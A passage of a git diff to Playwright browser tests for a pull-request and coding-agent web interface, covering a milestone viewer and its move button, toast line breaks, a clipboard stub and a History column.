   await p.route('**/api/milestones', (r) => { asked += 1; return asked === 1 ? r.fulfill({ status: 500, json: { error: 'no' } }) : r.fulfill({ json: MILESTONES }); });
   await p.reload();
-  await p.waitForSelector(MS);
+  await p.waitForSelector(ML);
   await p.waitForTimeout(200);
   const before = asked;
   assert.ok(before >= 1, 'the read was made');
@@ -905,21 +1668,21 @@ test('a failed read of the milestones waits for the picker to be reached before 
   await polled;
   await p.locator('#pr-head .pr-title', { hasText: 'Retitled on GitHub' }).waitFor();
   assert.equal(asked, before, 'a repaint did not read them again');
-  await p.locator(MS).hover();
-  await p.waitForSelector(`${MS}[data-listed]`);
+  await p.locator(ML).hover();
+  await p.waitForSelector(`${ML}[data-listed]`);
   await p.close();
 });
 
 // The ten seconds between reads were one clock for every repository, so a
 // list read for one held up the retry of another's failed first read, and the
 // picker offered nothing until they had passed.
-test('a failed read for a new repository is tried again as soon as the picker is reached', { skip }, async () => {
+test('a failed read for a new repository is tried again as soon as the line is reached', { skip }, async () => {
   const p = await newPage({ clock: true });
-  await p.waitForSelector(`${MS}[data-listed]`);
+  await p.waitForSelector(`${ML}[data-listed]`);
   // A fresh list for this repository, read now, starts the ten seconds.
   await p.clock.fastForward(11_000);
   const read = p.waitForResponse('**/api/milestones');
-  await p.locator(MS).hover();
+  await p.locator(ML).hover();
   await read;
   let asked = 0;
   await p.route('**/api/milestones', (r) => {
@@ -935,81 +1698,114 @@ test('a failed read for a new repository is tried again as soon as the picker is
   await p.evaluate(() => document.dispatchEvent(new Event('visibilitychange')));
   await p.clock.runFor(100);
   await failed;
-  await p.waitForSelector(`${MS}[data-pr$="/o/elsewhere/pull/5"]:not([data-listed])`);
-  await p.locator(MS).hover();
-  await p.waitForSelector(`${MS}[data-listed]`, { timeout: 5_000 });
-  assert.deepEqual(await pickerRows(p, 'milestone'), ['no milestone — needs triage', 'Theirs']);
+  await p.waitForSelector(`${ML}[data-pr$="/o/elsewhere/pull/5"]:not([data-listed])`);
+  await p.locator(ML).hover();
+  await p.waitForSelector(`${ML}[data-listed]`, { timeout: 5_000 });
+  await openViewer(p);
+  assert.deepEqual(await pickerRows(p, 'milestone'), ['No milestone', 'Theirs']);
   assert.equal(asked, 2);
   await p.close();
 });
 
-// While a pick is on its way the picker says what was picked and takes no other.
-// That was a `disabled` on one node, gone with any repaint: a poll, or a tab
-// click, brought back an enabled picker showing the old milestone, as if the
-// pick had been undone, with a second one there to be made.
-test('a pick on its way survives a repaint, disabled and showing what was picked', { skip }, async () => {
+// While a move is on its way the button says so and takes no second press.
+// That was a `disabled` on one node once, gone with any repaint: a poll
+// brought back an enabled control, as if the move had been undone, with a
+// second one there to be made.
+test('a move on its way survives a repaint, its button disabled and saying so', { skip }, async () => {
   const p = await newPage({ clock: true });
-  await p.waitForSelector(`${MS}[data-listed]`);
+  await p.waitForSelector(`${ML}[data-listed]`);
+  await openViewer(p);
+  await pickRow(p, 'milestone', '4');
+  await p.waitForSelector('#pr-body .ms-move');
   let release;
   const held = new Promise((r) => { release = r; });
   await p.route('**/api/pr/milestone', async (r) => { await held; return r.fulfill({ json: { milestone: { number: 4, title: 'Needed soon', dueOn: null } } }); });
   await p.route('**/api/status', (r) => r.fulfill({ json: { ...status, pr: { ...pr, title: 'Retitled on GitHub' } } }));
   const sent = p.waitForRequest('**/api/pr/milestone');
-  await pickRow(p, 'milestone', '4');
+  await p.locator('#pr-body .ms-move').click();
   await sent;
   const polled = p.waitForResponse('**/api/status');
   await p.clock.fastForward(61_000);
   await polled;
   await p.locator('#pr-head .pr-title', { hasText: 'Retitled on GitHub' }).waitFor();
-  const sel = p.locator(MS);
-  assert.equal(await sel.isDisabled(), true, 'after a poll');
-  assert.equal(await sel.locator('.picker-value').textContent(), 'Needed soon');
-  await p.locator('#pr-head .tabs button', { hasText: 'Stack' }).click();
-  assert.equal(await sel.isDisabled(), true, 'after a tab click');
-  assert.equal(await milestoneOn(p), '4');
-  // Disabled, it opens no list to pick another from.
-  await sel.click({ force: true });
-  assert.equal(await isPickerOpen(p, 'milestone'), false);
+  const move = p.locator('#pr-body .ms-move');
+  assert.deepEqual([await move.isDisabled(), await move.textContent()], [true, 'Moving…'], 'after a poll');
+  assert.equal(await milestoneOn(p), '4', 'and still looking where it was');
   release();
-  await p.waitForSelector(`#pr-head .pr-milestone:not(.untriaged) button.picker:not(:disabled)`);
-  assert.equal(await milestoneOn(p), '4');
+  await p.waitForSelector('#pr-body .ms-standing.on');
+  assert.equal(await p.locator('#pr-body .ms-move').count(), 0);
   await p.close();
 });
 
-// What #188 was about. The line was a native select, whose every change wrote
-// to GitHub and which changes on a bare key while it is closed: a letter on
-// its way to the terminal moved the pull request, and an arrow did on Linux
-// and Windows. The picker's button takes no key but the ones that open it,
-// and the wheel over it scrolls nothing into being picked.
-test('no key and no wheel on the closed milestone picker picks anything', { skip }, async () => {
+// A move GitHub refuses is a toast with its reason, and the button is there
+// to press again, the pull request where it still is.
+test('a refused move says why and leaves the pull request where it was', { skip }, async () => {
   const p = await newPage();
-  await p.waitForSelector(`${MS}[data-listed]`);
-  await p.focus(MS);
+  await p.route('**/api/pr/milestone', (r) => r.fulfill({ status: 500, json: { error: 'gh: Validation Failed (HTTP 422)' } }));
+  await p.waitForSelector(`${ML}[data-listed]`);
+  await openViewer(p);
+  await pickRow(p, 'milestone', '4');
+  await p.locator('#pr-body .ms-move').click();
+  await p.locator('#toast.bad', { hasText: 'Validation Failed' }).waitFor();
+  await p.waitForSelector('#pr-body .ms-standing.none .ms-move:not(:disabled)');
+  assert.equal(await p.locator('#pr-body .ms-move').textContent(), 'Add it here');
+  assert.equal(await p.locator(ML).getAttribute('class'), 'pr-milestone untriaged on');
+  await p.close();
+});
+
+// A read of the milestone that fails says so in the viewer, where the list
+// would be, and ⟳ asks again.
+test('a failed read of a milestone says so in the viewer, and reading again clears it', { skip }, async () => {
+  const p = await newPage({ st: onFour });
+  let fail = true;
+  await p.route('**/api/milestone', (r) => (fail ? r.fulfill({ status: 500, json: { error: 'error connecting to api.github.com' } })
+    : r.fulfill({ json: viewOf(r.request().postDataJSON().number) })));
+  await p.waitForSelector(`${ML}[data-listed]`);
+  await openViewer(p);
+  assert.equal(await p.locator('#pr-body .ms-error').textContent(), 'error connecting to api.github.com');
+  assert.equal(await p.locator('#pr-body .ms-row').count(), 0);
+  fail = false;
+  await p.locator('#pr-body .ms-refresh').click();
+  await p.waitForSelector('#pr-body .ms-row');
+  assert.equal(await p.locator('#pr-body .ms-error').count(), 0);
+  await p.close();
+});
+
+// A milestone with more open than was read says how many came.
+test('a milestone with more open than was read says so under the list', { skip }, async () => {
+  const p = await newPage({ st: onFour });
+  await p.route('**/api/milestone', (r) => r.fulfill({ json: { ...viewOf(4), total: 640 } }));
+  await p.waitForSelector(`${ML}[data-listed]`);
+  await openViewer(p);
+  assert.equal(await p.locator('#pr-body .ms-cut').textContent(), 'The 6 read of the 640 open on this milestone; the rest are on GitHub.');
+  await p.close();
+});
+
+// What #188 was about, which the picker still holds to though a pick here
+// only changes what is looked at: its button takes no key but the ones that
+// open it, in the open list the arrows move a highlight and letters narrow
+// the rows, and only Enter on the highlighted row, or a click, is a pick.
+test('no key on the closed picker changes the milestone looked at, and in the open list only Enter does', { skip }, async () => {
+  const p = await newPage();
+  await p.waitForSelector(`${ML}[data-listed]`);
+  await openViewer(p);
+  await p.focus(VP);
   for (const key of ['n', 'v', 'ArrowRight', 'ArrowLeft', 'PageDown', 'PageUp', 'Home', 'End']) {
     await p.keyboard.press(key);
     assert.equal(await isPickerOpen(p, 'milestone'), false, key);
     assert.equal(await milestoneOn(p), '', key);
   }
-  await p.locator(MS).hover();
+  await p.locator(VP).hover();
   await p.mouse.wheel(0, 300);
   await p.mouse.wheel(0, -300);
   await p.waitForTimeout(100);
   assert.equal(await milestoneOn(p), '');
-  assert.equal(p.milestonePicks, undefined, 'nothing went to GitHub');
-  await p.close();
-});
-
-// In the open list the arrows move a highlight and letters narrow the rows,
-// and neither is a pick: that is Enter on the highlighted row, or a click.
-test('arrows and letters in the open milestone list only browse, and Enter picks the highlighted row', { skip }, async () => {
-  const p = await newPage();
-  await p.waitForSelector(`${MS}[data-listed]`);
-  await p.focus(MS);
+  await p.focus(VP);
   await p.keyboard.press('ArrowDown');
   await p.waitForSelector(`${popOf('milestone')}:popover-open`);
   assert.ok(await p.evaluate(() => document.activeElement.matches('.picker-search')), 'the caret is in the search field');
   const at = () => p.locator(`${popOf('milestone')} [role=option][aria-selected=true]`).getAttribute('data-key');
-  assert.equal(await at(), '', 'on the row the pull request is on: none');
+  assert.equal(await at(), '', 'on the row being looked at: none');
   await p.keyboard.press('ArrowDown');
   await p.keyboard.press('ArrowDown');
   assert.equal(await at(), '4');
@@ -1025,11 +1821,11 @@ test('arrows and letters in the open milestone list only browse, and Enter picks
   assert.deepEqual(await pickerRows(p, 'milestone'), ['Not urgent']);
   assert.equal(await at(), '3', 'the first match');
   await p.waitForTimeout(100);
-  assert.equal(p.milestonePicks, undefined, 'nothing went to GitHub yet');
+  assert.equal(await milestoneOn(p), '', 'nothing has been picked yet');
   await p.keyboard.press('Escape');
   assert.equal(await isPickerOpen(p, 'milestone'), false);
-  assert.equal(p.milestonePicks, undefined, 'nor on Escape');
-  assert.ok(await p.evaluate(() => document.activeElement.matches('#pr-head .pr-milestone button.picker')), 'the focus is back on the button');
+  assert.equal(await milestoneOn(p), '', 'nor on Escape');
+  assert.ok(await p.evaluate(() => document.activeElement.matches('#pr-body .ms-pick button.picker')), 'the focus is back on the button');
   // Opened again it has forgotten what was typed.
   await p.keyboard.press('ArrowDown');
   assert.equal((await pickerRows(p, 'milestone')).length, 4);
@@ -1039,32 +1835,17 @@ test('arrows and letters in the open milestone list only browse, and Enter picks
   assert.equal(await isPickerOpen(p, 'milestone'), true, 'Enter on no row is nothing');
   await p.locator(`${popOf('milestone')} .picker-search`).fill('soon');
   await p.keyboard.press('Enter');
-  await p.waitForSelector('#pr-head .pr-milestone:not(.untriaged) a');
-  assert.deepEqual(p.milestonePicks, [{ url: pr.url, number: 4 }]);
+  await p.waitForSelector(`${VP}[data-on="4"]`);
+  assert.equal(p.milestonePicks, undefined, 'and a pick is a look: nothing went to GitHub');
   await p.close();
 });
 
-// A pick GitHub refuses is a toast with its reason, and the picker goes back
-// to where the pull request still is rather than showing a pick that never
-// happened.
-test('a refused milestone pick says why and puts the picker back', { skip }, async () => {
-  const p = await newPage();
-  await p.route('**/api/pr/milestone', (r) => r.fulfill({ status: 500, json: { error: 'gh: Validation Failed (HTTP 422)' } }));
-  await p.waitForSelector(`${MS}[data-listed]`);
-  await pickRow(p, 'milestone', '4');
-  await p.locator('#toast.bad', { hasText: 'Validation Failed' }).waitFor();
-  await p.waitForSelector('#pr-head .pr-milestone.untriaged button.picker:not(:disabled)');
-  assert.equal(await milestoneOn(p), '');
-  await p.close();
-});
-
-// The list is not in the head, so the head is redrawn whole by a poll and the
+// The list is not in the pane, so the pane is redrawn whole by a poll and the
 // list stays as it was: open, with what was typed and the caret in its field.
-// With the native select the page had to guess at an open dropdown from the
-// focus and draw the head around the very same node.
-test('a poll that lands while the milestone list is open redraws the head and leaves the list open', { skip }, async () => {
+test('a poll that lands while the milestone list is open redraws the pane and leaves the list open', { skip }, async () => {
   const p = await newPage({ clock: true });
-  await p.waitForSelector(`${MS}[data-listed]`);
+  await p.waitForSelector(`${ML}[data-listed]`);
+  await openViewer(p);
   await p.route('**/api/status', (r) => r.fulfill({ json: { ...status, pr: { ...pr, title: 'Retitled on GitHub', state: 'MERGED', updatedAt: '2026-09-20T00:00:00Z', milestone: null } } }));
   await openPicker(p, 'milestone');
   await p.keyboard.type('n');
@@ -1079,55 +1860,60 @@ test('a poll that lands while the milestone list is open redraws the head and le
   assert.ok(await p.evaluate(() => document.activeElement.matches('.picker-search')), 'with the focus still');
   assert.equal(await p.locator(`${popOf('milestone')} [aria-selected=true]`).getAttribute('data-key'), '4', 'and the highlight where it was');
   // Anchored to the button the redraw drew, not left where the old one was.
-  const [pop, button] = [await p.locator(popOf('milestone')).boundingBox(), await p.locator(MS).boundingBox()];
+  const [pop, button] = [await p.locator(popOf('milestone')).boundingBox(), await p.locator(VP).boundingBox()];
   assert.ok(Math.abs(pop.y - (button.y + button.height)) < 6, `under its button: ${pop.y} against ${button.y + button.height}`);
-  const rows = await p.$$eval('#pr-head > *', (rs) => rs.map((r) => r.className.split(' ').slice(0, 2).join(' ')));
-  assert.equal(rows.filter((r) => r === 'meta pr-milestone').length, 1, 'one line');
+  assert.equal(await p.locator(ML).count(), 1, 'one line');
   await p.close();
 });
 
 // The read that opening the list starts is for the list being read, so its
 // answer has to reach it where it is.
 test('milestones read as the list opens are added to it in place', { skip }, async () => {
-  const p = await newPage({ clock: true, st: { ...status, pr: { ...pr, milestone: { number: 4, title: 'Needed soon', dueOn: null } } } });
-  await p.waitForSelector(`${MS}[data-listed]`);
+  const p = await newPage({ clock: true, st: onFour });
+  await p.waitForSelector(`${ML}[data-listed]`);
+  await openViewer(p);
+  // Off the line first, as above: a late reach of it once the clock has moved
+  // on is the read this test waits for, sent before the list opens, and the
+  // list's own open then falls inside its ten seconds and reads nothing.
+  await p.mouse.move(0, 0);
   await p.route('**/api/milestones', (r) => r.fulfill({ json: { ...MILESTONES, milestones: [
     { number: 4, title: 'Needed soon', dueOn: null }, { number: 1, title: 'v1.0', dueOn: '2026-11-01T00:00:00Z' },
     { number: 6, title: 'Made since', dueOn: null }] } }));
   await p.clock.fastForward(11_000);
   const read = p.waitForResponse('**/api/milestones');
-  await p.focus(MS);
+  await p.focus(VP);
   await p.keyboard.press('ArrowDown');
   await read;
   await p.locator(`${popOf('milestone')} [role=option]`, { hasText: 'Made since' }).waitFor();
-  assert.deepEqual(await pickerRows(p, 'milestone'), ['no milestone', 'v1.0', 'Made since', 'Needed soon'], 'in rank, and "Not urgent" has gone');
+  assert.deepEqual(await pickerRows(p, 'milestone'), ['No milestone', 'v1.0', 'Made since', 'Needed soon'], 'in rank, and "Not urgent" has gone');
   assert.equal(await p.locator(`${popOf('milestone')} [aria-selected=true]`).getAttribute('data-key'), '4', 'the highlight stays on its row');
   assert.ok(await p.evaluate(() => document.activeElement.matches('.picker-search')), 'with the focus still');
   await p.close();
 });
 
-// The same in the other direction: an open list follows the pull request.
+// The same in the other direction: a viewer nobody has pointed elsewhere
+// follows the pull request to the milestone it was put on, on GitHub.
 test('an open milestone list follows a milestone changed on GitHub', { skip }, async () => {
   const p = await newPage({ clock: true });
-  await p.waitForSelector(`${MS}[data-listed]`);
+  await p.waitForSelector(`${ML}[data-listed]`);
+  await openViewer(p);
   await p.route('**/api/status', (r) => r.fulfill({ json: { ...status, pr: { ...pr, milestone: { number: 3, title: 'Not urgent', dueOn: null } } } }));
   await openPicker(p, 'milestone');
   const polled = p.waitForResponse('**/api/status');
   await p.clock.fastForward(61_000);
   await polled;
-  await p.waitForSelector('#pr-head .pr-milestone:not(.untriaged) button.picker');
+  await p.waitForSelector(`${ML}:not(.untriaged)`);
   assert.equal(await milestoneOn(p), '3');
   assert.equal(await p.locator(`${popOf('milestone')} [aria-current=true]`).getAttribute('data-key'), '3');
-  assert.equal((await pickerRows(p, 'milestone'))[0], 'no milestone', 'no longer asking for triage');
   await p.close();
 });
 
-// A list open for one pull request is a pick about the wrong one once the pane
-// has moved, so the move shuts it. The server refuses a pick about a pull
-// request no longer on screen, which this keeps from ever being sent.
+// A list open for one pull request is about the wrong one once the pane has
+// moved, so the move shuts it, with the viewer it belongs to.
 test('a poll that moves the pane to another pull request shuts the open milestone list', { skip }, async () => {
   const p = await newPage({ clock: true });
-  await p.waitForSelector(`${MS}[data-listed]`);
+  await p.waitForSelector(`${ML}[data-listed]`);
+  await openViewer(p);
   const other = { ...pr, url: `${REPO}/pull/999`, number: 999, title: 'Another pull request' };
   await p.route('**/api/status', (r) => r.fulfill({ json: { ...status, pr: other } }));
   await openPicker(p, 'milestone');
@@ -1136,24 +1922,29 @@ test('a poll that moves the pane to another pull request shuts the open mileston
   await polled;
   await p.locator('#pr-head .pr-title', { hasText: 'Another pull request' }).waitFor();
   assert.equal(await isPickerOpen(p, 'milestone'), false);
+  // And a move made from the viewer, opened again, is about the one now on screen.
+  await openViewer(p);
   await pickRow(p, 'milestone', '4');
-  await p.waitForSelector('#pr-head .pr-milestone:not(.untriaged) a');
+  await p.locator('#pr-body .ms-move').click();
+  await p.waitForSelector('#pr-body .ms-standing.on');
   assert.deepEqual(p.milestonePicks, [{ url: other.url, number: 4 }]);
   await p.close();
 });
 
 // And so does one that leaves the pane with no pull request at all, where
-// there is no milestone line for the list to hang from.
+// there is no milestone line, and no viewer, for the list to hang from.
 test('a poll that leaves the branch with no pull request shuts the open milestone list', { skip }, async () => {
   const p = await newPage({ clock: true });
-  await p.waitForSelector(`${MS}[data-listed]`);
+  await p.waitForSelector(`${ML}[data-listed]`);
+  await openViewer(p);
   await p.route('**/api/status', (r) => r.fulfill({ json: { ...status, pr: null } }));
   await openPicker(p, 'milestone');
   const polled = p.waitForResponse('**/api/status');
   await p.clock.fastForward(61_000);
   await polled;
-  await p.waitForSelector('#pr-head .pr-milestone', { state: 'detached' });
+  await p.waitForSelector(ML, { state: 'detached' });
   assert.equal(await isPickerOpen(p, 'milestone'), false);
+  assert.equal(await p.locator('#pr-body .ms-pick').count(), 0);
   await p.close();
 });
 
@@ -1591,7 +2382,7 @@ test('Alt+/ shows every shortcut, from the terminal too, and Escape puts the foc
   await fresh.locator('#term-host').click();
   await fresh.keyboard.press('Alt+Slash');
   await fresh.waitForFunction(() => document.getElementById('keys').open);
-  // agentPage is on Linux (onLinux, below), so the sheet spells Alt+V as the
+  // newPage is on Linux, so the sheet spells Alt+V as the
   // table does, on a Mac too; keyLabel's ⌥V is the unit test's.
   const documented = readFileSync(new URL('../../docs/Panes.md', import.meta.url), 'utf8')
     .split('\n').map((l) => l.match(/^\| (Alt\+\S+) /)?.[1]).filter(Boolean);
@@ -1599,6 +2390,7 @@ test('Alt+/ shows every shortcut, from the terminal too, and Escape puts the foc
   assert.deepEqual(await fresh.$$eval('#keys-list kbd', (els) => els.map((el) => el.textContent)), documented);
   assert.match(await fresh.textContent('#keys-note'), /from the coding agent's terminal too/);
   assert.match(await fresh.textContent('#keys-note'), /as on a US keyboard/, 'a binding is a place, not a character');
+  assert.match(await fresh.textContent('#keys-note'), /Hold Alt to see the keys/);
   await fresh.keyboard.press('Escape');
   await fresh.waitForFunction(() => !document.getElementById('keys').open);
   assert.equal(await fresh.evaluate(() => !!document.activeElement?.closest('#term-host')), true, 'focus back in the terminal');
@@ -1940,10 +2732,14 @@ test('no way in folds every pane: the terminal\'s fold, a reload, a closed diff'
 // The bar's path cannot be selected (app.js says why), so ⧉ copies it: from
 // the repository root, open or folded, without folding, and a refusal says so.
 // The clipboard is a stub: Firefox gives a page no way to read it back, and
-// Chromium only with a permission. The real writeText on localhost was
-// checked by hand in both engines (2026-10-09). An init, so it runs in the
-// page: what it wrote is window.copiedText, and window.refuseClipboard makes
-// the next write throw the way a browser's refusal does.
+// Chromium only with clipboard-read -- which also lets a page write with no
+// user activation, so a test granted it would pass a copy a user's browser
+// refuses (tools/clipboard-probe.mjs says how a first version was fooled).
+// The real writeText on localhost was checked by hand in both engines
+// (2026-10-09), and the refusal after a long drag is that probe's to check.
+// An init, so it runs in the page: what it wrote is window.copiedText, and
+// window.refuseClipboard makes the next write throw the way a browser's
+// refusal does.
 const stubClipboard = () => {
   window.copiedText = [];
   Object.defineProperty(navigator, 'clipboard', { value: { writeText: async (t) => {
@@ -2016,6 +2812,23 @@ test('every toast has its ✕ in the top right corner, clear of the text', { ski
     assert.equal(x.top, x.pad, `level with the first line (${kind})`);
     assert.ok(x.padRight >= x.right + x.fontSize, `text padded ${x.padRight}px, ✕ needs ${x.right + x.fontSize}px (${kind})`);
   }
+  await fresh.close();
+});
+
+// A toast keeps its message's line breaks: the Switch's refusal for another
+// prcoder in the working copy (startOnPr in git.js) is two lines, as the CLI
+// prints it, and the toast ran them together into one sentence.
+test('a toast keeps its message\'s line breaks', { skip }, async () => {
+  const fresh = await newPage();
+  const [one, two] = await fresh.evaluate(async () => {
+    const { toast } = await import('/ui.js');
+    const el = document.getElementById('toast');
+    toast('Short.  Lines.', true);
+    const one = el.getBoundingClientRect().height;
+    toast('Short.\nLines.', true);
+    return [one, el.getBoundingClientRect().height];
+  });
+  assert.ok(two > one * 1.5, `one line ${one}px, two ${two}px`);
   await fresh.close();
 });
 
@@ -2167,13 +2980,27 @@ test('a page loaded again says why the session is new, and links to the fix unle
   await p.close();
 });
 
-// The History tab and the last-prompt notice, from a listing the route
+// With no history to read (--no-history, another agent), the ↺ is not drawn
+// at all: an ID rule's display outranks `[hidden]`, and once left a bare ↺
+// in the header that did nothing.
+test('the History button is hidden when there is no history to read', { skip }, async () => {
+  const p = await newPage();
+  await p.waitForSelector('#queue-input');
+  await p.waitForFunction(() => document.querySelector('#queue')?.classList.contains('history-off'));
+  assert.equal(await p.locator('#queue-history-toggle').isVisible(), false);
+  assert.equal(await p.locator('#queue-history').isVisible(), false);
+  await p.close();
+});
+
+// The History column and the last-prompt notice, from a listing the route
 // answers: the notice first, since it is up as soon as the agent connects,
 // sticky and text only; Enter in the terminal takes it down.
-// Then the tab: the days by the local calendar, the titled session and the
-// worktree's, the slash command marked, every row with its time and a copy
-// button named by words, and the search narrowing the rows and the count.
-test('the History tab lists what was sent by day and session, and the last prompt is a notice', { skip }, async () => {
+// Then the column, minimised here as a page that last left it so opens: the
+// last stage on the header's ↺, and one click to open it beside Local -- the
+// days by the local calendar, the titled session and the worktree's, the
+// slash command marked, every row with its time and a copy button named by
+// words, and the search narrowing the rows.
+test('the History column lists what was sent by day and session, and the last prompt is a notice', { skip }, async () => {
   const S = '6f1a2b3c-4d5e-4f60-8a9b-0c1d2e3f4a5b';
   const T = 'a1b2c3d4-e5f6-4a7b-8c9d-0e1f2a3b4c5d';
   // Fixed local times, so the day labels and the clock are the same at any
@@ -2188,15 +3015,28 @@ test('the History tab lists what was sent by day and session, and the last promp
       { at: at - 16 * 60_000, text: 'check the milestone line', session: T, where: 'data/wt-1' },
     ],
     sessions: { [S]: { title: 'A titled session' } },
-    read: at, skipped: 0,
+    read: at, skipped: 0, version: 'v1',
   };
   // What the agent is typed, and what Local is saved, for the rows' ▶ and ↓;
-  // and every read of the file, with its body.
+  // and every read of the file, with its body. A read that hands the version
+  // back is told `unchanged`, as the server tells it when the file has not
+  // moved, so it leaves the rows alone. Answered in full, the read that
+  // reopening the column starts would rebuild the rows whenever it landed, and
+  // landing between the focus on a row's button and the Alt+H below would take
+  // the focus to <body>, so the ↺ would never be given it. That loss of focus
+  // is the page's own, for a read that does bring something: #244.
   const typed = [];
   let queue = [];
   const reads = [];
   const p = await newPage({
-    history: (r) => { reads.push(r.request().postDataJSON()); return r.fulfill({ json: { enabled: true, ...listing } }); },
+    init: () => localStorage.setItem('prcoder:history', 'off'),
+    history: (r) => {
+      const body = r.request().postDataJSON();
+      reads.push(body);
+      return r.fulfill({ json: body?.have === listing.version
+        ? { enabled: true, unchanged: true, version: listing.version, read: listing.read }
+        : { enabled: true, ...listing } });
+    },
     pty: (ws) => ws.onMessage((m) => {
       const msg = JSON.parse(m);
       if (msg.type === 'input') typed.push(msg.data);
@@ -2206,31 +3046,47 @@ test('the History tab lists what was sent by day and session, and the last promp
     if (r.request().method() === 'PUT') queue = r.request().postDataJSON().items;
     return r.fulfill({ json: queue });
   });
+  const toggle = p.locator('#queue-history-toggle');
   const line = '#notices > li[data-kind="last-prompt"]';
   await p.waitForSelector(line);
   assert.match(await p.textContent(`${line} .text`), /^Last prompt, .+ \(Today 00:05\): \/code-review high$/);
   // Text only: its one button is the list's ✕, not a ▶.
   assert.equal(await p.locator(`${line} button`).count(), 1);
-  // The file is read when the page opens, so the count is on the tab before
-  // a visit, and the notice is drawn from the same read -- one, whole, with
-  // no `limit` of its own. Enter in the terminal is the next prompt, which
-  // takes the notice down and, a second later, has the file read again with
-  // the tab not showing, so the count keeps up.
-  await p.waitForFunction(() => document.querySelector('#queue-body .tab[data-tab="history"]')?.textContent === 'History (1)');
-  assert.deepEqual(reads, [null], 'one read on opening, for the tab and the notice both');
+  // The file is read when the page opens, so the last stage is on the ↺ with
+  // the column minimised, and the notice is drawn from the same read -- one,
+  // whole, with no `limit` of its own. Enter in the terminal is the next
+  // prompt, which takes the notice down and, a second later, has the file
+  // read again with the column still minimised, so the stage keeps up.
+  await p.waitForFunction(() => /^↺ \/code-review /.test(document.querySelector('#queue-history-toggle')?.textContent ?? ''));
+  // The ↺ says the last stage: the newest command sent from the working copy
+  // itself, how long ago, and nothing after it here; the hover has it in words.
+  assert.match(await toggle.textContent(), /^↺ \/code-review (now|\d+[mh])$/);
+  assert.match(await toggle.getAttribute('title'), /^show what you sent the coding agent \(Alt\+H\)\n\/code-review high, .+ \(Today 00:05\)$/);
+  assert.deepEqual(reads, [{}], 'one read on opening, for the stage and the notice both');
+  assert.equal(await toggle.getAttribute('aria-pressed'), 'false');
+  assert.equal(await p.locator('#queue-history').isVisible(), false, 'minimised, as it was left');
+  assert.equal(await p.locator('#queue-body .tab', { hasText: /History/ }).count(), 0, 'and not a tab');
   const before = reads.length;
   const again = p.waitForResponse('**/api/history');
   await p.locator('#term-host textarea').press('Enter');
   await p.waitForSelector(line, { state: 'detached' });
   await again;
   assert.equal(reads.length, before + 1, 'one read for the prompt sent');
-  assert.equal(await p.locator('#queue-body .history-pane').count(), 0, 'read with the tab not showing');
+  assert.equal(await p.locator('#queue-history').isVisible(), false, 'read with the column minimised');
 
-  // A visit draws the listing already read.
-  await p.locator('#queue-body .tab', { hasText: /^History/ }).click();
-  await p.waitForSelector('#queue-body .fold.day');
-  assert.equal(reads.length, before + 1, 'the visit reads nothing');
-  assert.equal(await p.locator('#queue-body .tab', { hasText: /^History/ }).innerText(), 'History (1)', 'the count is today\'s prompts');
+  // Opening it reads once more, since what it holds may be as old as the
+  // time it was shut, and says so on the button and in storage. Local stays
+  // beside it.
+  const opened = p.waitForResponse('**/api/history');
+  await toggle.click();
+  await opened;
+  await p.waitForSelector('#queue-history .fold.day');
+  assert.equal(reads.length, before + 2, 'the opening reads');
+  assert.equal(await toggle.getAttribute('aria-pressed'), 'true');
+  assert.match(await toggle.getAttribute('aria-label'), /^hide what you sent the coding agent/);
+  assert.equal(await p.evaluate(() => localStorage.getItem('prcoder:history')), 'on');
+  assert.match(await p.locator('#queue-body .tab.on').innerText(), /^Local/, 'beside the tab that was showing');
+  assert.match(await toggle.textContent(), /^↺ \/code-review /, 'the same open as minimised');
   assert.match(await p.locator('#queue-body .history-pane .pull-note').innerText(), /^Read /, 'when the file was read, under the days');
   const days = await p.$$eval('#queue-body .fold.day', (gs) => gs.map((g) => ({
     label: g.querySelector('h3').firstChild.textContent, count: g.querySelector('.count').textContent, open: g.open,
@@ -2258,15 +3114,180 @@ test('the History tab lists what was sent by day and session, and the last promp
   await p.locator('#queue-body .item.history .actions button').nth(3).click();
   for (let i = 0; typed.length < 2 && i < 100; i++) await new Promise((r) => setTimeout(r, 50));
   assert.deepEqual(typed, ['\r', 'fix the thing second line of the same prompt']);
-  // ↓ copies it into Local, untagged, and says so; the tab stays.
+  // ↓ copies it into Local, untagged, and says so; the row lands in the
+  // list beside the column, which stays as it was.
   await p.locator('#queue-body .item.history .actions button').nth(7).click();
   await p.waitForFunction(() => document.querySelector('#toast')?.textContent.startsWith('added to your queue'));
   assert.deepEqual(queue.map((i) => [i.text, i.issue]), [['check the milestone line', null]]);
-  assert.ok(await p.locator('#queue-body .fold.day').count(), 'still on the History tab');
+  await p.waitForFunction(() => document.querySelectorAll('#queue-list .item').length === 1);
+  assert.equal(await p.locator('#queue-history .fold.day').count(), 2, 'the column is still there');
+  // The search narrows the rows and each day's badge; the ↺ goes on saying
+  // the stage, as it does minimised.
+  await p.locator('#queue-history-search').fill('the');
+  await p.waitForFunction(() => document.querySelectorAll('#queue-body .item.history').length === 2);
+  assert.match(await toggle.textContent(), /^↺ \/code-review /, 'nothing of the search');
   await p.locator('#queue-history-search').fill('milestone');
   await p.waitForFunction(() => document.querySelectorAll('#queue-body .item.history').length === 1);
-  assert.equal(await p.locator('#queue-body .tab', { hasText: /^History/ }).innerText(), 'History (1)', 'the count is the matches');
   assert.equal(await p.locator('#queue-body .fold.day').count(), 1, 'a day without a match is left out');
+  // Its width is a gutter's, as the diff outline's is: a key moves it.
+  const width = () => p.locator('#queue-history').evaluate((e) => e.getBoundingClientRect().width);
+  const was = await width();
+  await p.locator('#gut-history').press('ArrowLeft');
+  assert.equal(Math.round(await width() - was), 10, 'ten pixels wider for a key to the left');
+  await toggle.click();
+  assert.equal(await p.locator('#queue-history').isVisible(), false);
+  assert.equal(await p.evaluate(() => localStorage.getItem('prcoder:history')), 'off');
+  // Alt+H presses the ↺, from the terminal too.
+  await p.locator('#term-host textarea').focus();
+  await p.keyboard.press('Alt+KeyH');
+  assert.equal(await toggle.getAttribute('aria-pressed'), 'true');
+  assert.equal(await p.locator('#queue-history').isVisible(), true);
+  // Minimised from a row's button, the focus moves to the ↺ rather than
+  // staying on a button that is no longer shown.
+  await p.locator('#queue-history .item.history button').first().focus();
+  await p.keyboard.press('Alt+KeyH');
+  assert.equal(await p.locator('#queue-history').isVisible(), false);
+  assert.equal(await p.evaluate(() => document.activeElement?.id), 'queue-history-toggle', 'the focus is on the ↺');
+  await p.close();
+});
+
+// Open is how the page knows the history is wanted, so only then is it read
+// on a timer: every five seconds, in a page that is in view. A read that
+// brings nothing leaves the rows alone; one that brings a prompt draws it as
